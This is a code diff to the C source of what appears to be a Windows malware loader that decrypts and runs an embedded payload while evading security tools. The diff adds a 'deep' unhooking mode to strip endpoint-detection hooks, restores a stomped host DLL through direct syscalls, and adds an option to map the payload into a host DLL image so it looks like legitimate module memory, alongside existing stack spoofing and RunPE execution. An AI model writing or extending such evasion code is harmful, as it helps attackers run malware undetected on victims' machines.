@@ -56,6 +56,7 @@ typedef struct _LOADER_CTX {
     DWORD  dwProtectSsn;
     PVOID  pProtectTrampoline;
     BYTE*  pDecompressedPE;
+    PVOID  pPayloadViewBase;
 } LOADER_CTX;
 
 static void Loader_Die(LOADER_CTX* ctx, UINT code) {
@@ -105,7 +106,11 @@ static DWORD Loader_InitSyscalls(LOADER_CTX* ctx) {
 }
 
 static void Loader_Unhook(LOADER_CTX* ctx) {
-    if (ctx->opsecFlags & OPSEC_FLAG_UNHOOK)
+    if (!(ctx->opsecFlags & OPSEC_FLAG_UNHOOK))
+        return;
+    if (ctx->opsecFlags & OPSEC_FLAG_UNHOOK_ALL)
+        Unhook_RestoreAllDeep();
+    else
         Unhook_RestoreAll();
 }
 
@@ -250,8 +255,6 @@ static BOOL Loader_DecryptExec(LOADER_CTX* ctx) {
                                     &pOriginalDllBytes, &originalDllBytesSize);
     }
 
-    custom_memset(ctx->dll_indices, 0, sizeof(ctx->dll_indices));
-
     if (!execBuf) {
         ctx->pVirtualFree(ctx->pEncryptedPayload, 0, MEM_RELEASE);
         Loader_Die(ctx, 33);
@@ -318,6 +321,9 @@ static BOOL Loader_DecryptExec(LOADER_CTX* ctx) {
 
     custom_memset(execBuf, 0, ctx->mutatedStubSize);
 
+    /* Restore the stomped host before the next loader calls: the payload-host
+     * mapping below uses GetSystemDirectoryW/CreateFileW/Nt* and must not run
+     * while a host function used by those calls is still zeroed and non-exec. */
     if (pOriginalDllBytes && originalDllBytesSize) {
         custom_memcpy(execBuf, pOriginalDllBytes, originalDllBytesSize);
 
@@ -326,8 +332,30 @@ static BOOL Loader_DecryptExec(LOADER_CTX* ctx) {
         SetSyscallParams(ctx->dwProtectSsn, ctx->pProtectTrampoline);
         pNtProtect((HANDLE)-1, &pRestoreBase, &restoreSize, PAGE_EXECUTE_READ, &dwOldProtect);
 
-        ctx->pVirtualFree(pOriginalDllBytes, 0, MEM_RELEASE);
+        SIZE_T freeSize = 0;
+        pNtFreeVirtualMemory((HANDLE)-1, &pOriginalDllBytes, &freeSize, MEM_RELEASE);
     }
+
+    /* Optional: back the payload with a host DLL image (MEM_IMAGE) instead of
+     * the private RX allocation RunPE would make. Shellcode is unaffected. */
+    if ((ctx->opsecFlags & OPSEC_FLAG_PAYLOAD_STOMP) &&
+        !(ctx->opsecFlags & PAYLOAD_FLAG_IS_SHELLCODE) &&
+        ctx->pDecompressedPE &&
+        ctx->origDecompSize >= sizeof(IMAGE_DOS_HEADER) + sizeof(IMAGE_NT_HEADERS)) {
+        PIMAGE_DOS_HEADER pDos = (PIMAGE_DOS_HEADER)ctx->pDecompressedPE;
+        if (pDos->e_magic == IMAGE_DOS_SIGNATURE && pDos->e_lfanew > 0 &&
+            (DWORD)pDos->e_lfanew <= ctx->origDecompSize - sizeof(IMAGE_NT_HEADERS)) {
+            PIMAGE_NT_HEADERS pNt = (PIMAGE_NT_HEADERS)(ctx->pDecompressedPE + pDos->e_lfanew);
+            if (pNt->Signature == IMAGE_NT_SIGNATURE) {
+                ctx->pPayloadViewBase = ModuleImage_Map(pNt->OptionalHeader.SizeOfImage,
+                                                        ctx->dll_indices,
+                                                        &ctx->pPayloadViewBase);
+                if (!ctx->pPayloadViewBase)
+                    g_OpsecDiag |= OPSEC_DIAG_PAYLOAD_STOMP_FALLBACK;
+            }
+        }
+    }
+    custom_memset(ctx->dll_indices, 0, sizeof(ctx->dll_indices));
 
     if (pOverloadViewBase)
         pNtUnmapViewOfSection((HANDLE)-1, pOverloadViewBase);
@@ -372,12 +400,15 @@ static void Loader_RunPayload(LOADER_CTX* ctx) {
         void (*pPreExec)(void) = (ctx->opsecFlags & OPSEC_FLAG_NO_CALLSTACK)
                                      ? NULL : StackSpoof_Cleanup;
         DWORD runPeRes = RunPE(ctx->pDecompressedPE, ctx->origDecompSize, ctx->exportHash,
-                               ctx->exportSeed, ctx->pExportArg, pPreExec, ctx->opsecFlags);
+                               ctx->exportSeed, ctx->pExportArg, pPreExec, ctx->opsecFlags,
+                               ctx->pPayloadViewBase);
 
         custom_memset(ctx->pDecompressedPE, 0, ctx->origDecompSize);
         ctx->pVirtualFree(ctx->pDecompressedPE, 0, MEM_RELEASE);
 
         if (runPeRes != 0) {
+            if (ctx->pPayloadViewBase)
+                pNtUnmapViewOfSection((HANDLE)-1, ctx->pPayloadViewBase);
             Loader_Die(ctx, runPeRes);
             return;
         }
